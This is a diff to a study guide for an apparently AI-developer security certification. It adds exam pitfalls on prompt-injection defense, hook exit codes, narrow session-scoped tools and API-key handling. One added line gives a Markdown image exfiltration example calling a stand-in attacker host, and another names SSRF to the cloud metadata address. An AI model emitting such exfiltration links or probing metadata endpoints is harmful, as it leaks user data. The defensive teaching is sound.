@@ -1,6 +1,6 @@
 # 🔒 Domain 7: Security and Safety (`8%`)
 
-🎯 **Blueprint Target:** ~5 of 60 scored items (`CCDV-F` `v1.1`) · 🔑 **Named Skills (`v1.1`):** `Prompt Injection and Jailbreak Defense`, `Deterministic Guardrails and Least Privilege`, `API Key and Credential Handling` · 📚 **Core Modules:** [M08](../../../../08-AI-SECURITY-AND-GOVERNANCE/README.md), [M12](../../../../12-CODING-AGENTS-AND-AI-SDLC/README.md)
+🎯 **Blueprint Target:** ~5 of 60 scored items (`CCDV-F` `v1.1`) · 🔑 **Named Skills (`v1.1`):** `Prompt Injection and Jailbreak Defense`, `Deterministic Guardrails and Least Privilege`, `API Key and Credential Handling` · 🗺️ [Coverage Matrix](../Coverage-Matrix.md)
 
 ---
 
@@ -467,6 +467,8 @@ For the remaining Domain 7 look-alike pairs (`Prompt Warning` vs. `Quarantine + 
 3. **Exit code `1` is not exit code `2` in hooks:** Know which exit code/decision actually blocks execution (`exit 2` / `"deny"`) rather than logging a non-blocking warning.
 4. **Client-side API keys are always a vulnerability:** Web and mobile apps must route requests through a server-side proxy.
 5. **Deleting a Git commit does not secure an exposed key:** Always revoke and rotate the compromised key and audit usage logs.
+6. **`sanitizeHtml` does not block Markdown image exfiltration:** Browsers automatically fetch `![](https://attacker.example/p.png?u=...)` with zero clicks. Restrict `imageSources` / Content-Security-Policy (`CSP`) `img-src` to trusted hosts.
+7. **Avoid open-ended `query_hr(sql)` tools for multi-user apps:** Replace raw SQL tools with narrow, session-scoped tools (accepting no `employee_id` argument) that derive identity strictly from server-side authentication.
 
 ### 8.3 Split-Pane Exam Drills (Bug-Hunt Code + Dense-Prose Option Diff)
 
@@ -581,6 +583,11 @@ If you answered all four prompts cleanly from memory, verify your end-to-end rea
 - [ ] I distinguish direct vs. indirect prompt injection and defend with escaped XML delimiters, tool-less quarantine subagents (`tools=[]`), and output filtering *(if missed, review [Section 4.1](#41-prompt-injection-and-jailbreak-defense))*.
 - [ ] I enforce deterministic guardrails with `PreToolUse` hooks (`on_failure="block"` in SDK / exit code `2` in Claude Code), `SSRF`/path-traversal validation, least-privilege `AgentDefinition.tools`, and backend `RBAC` authorization *(if missed, review [Section 4.2](#42-deterministic-guardrails-and-least-privilege))*.
 - [ ] I use server-side API proxies (never client-embedded keys), workspace-scoped keys isolated per `dev`/`staging`/`prod`, zero-downtime rotation on leak, and usage monitoring *(if missed, review [Section 4.3](#43-api-key-and-credential-handling))*.
+
+> **Diagnostics, Reliable Approach & Exam Perspective:**
+> - **Diagnostics:** Inspect [`AD10`](../Artifact-Diagnostics/Diagnostics.md), [`AD13`](../Artifact-Diagnostics/Diagnostics.md), [`AD14`](../Artifact-Diagnostics/Diagnostics.md), [`AD20`](../Artifact-Diagnostics/Diagnostics.md), and [`AD22`](../Artifact-Diagnostics/Diagnostics.md) covering unescaped XML injection, `SSRF` (`169.254.169.254`), `file_id` `IDOR`, and `can_use_tool` skipped under `bypassPermissions`.
+> - **Reliable Approach:** Enforce defense-in-depth outside the model—tool-less quarantine (`tools=[]`) + `html.escape()`, domain/`imageSources` allowlists, narrow session-scoped tools (no `employee_id` arg), fail-closed `PreToolUse` hooks (exit `2`), and server-side key proxies.
+> - **Exam Perspective:** Cross out prompt-only defenses using Matrix #9 (`Prompt Instructions vs. Deterministic Guardrails`) in [Comparison-Matrices.md](../Cheat-Sheets/Comparison-Matrices.md), and practice [Question-Analysis-Framework.md](../Scenario-Bank/Question-Analysis-Framework.md) + [Mock-Exam-14](../Mock-Exams/Mock-Exam-14-Verbose-Reading-Pressure-Hard.md).
 
 ---
 
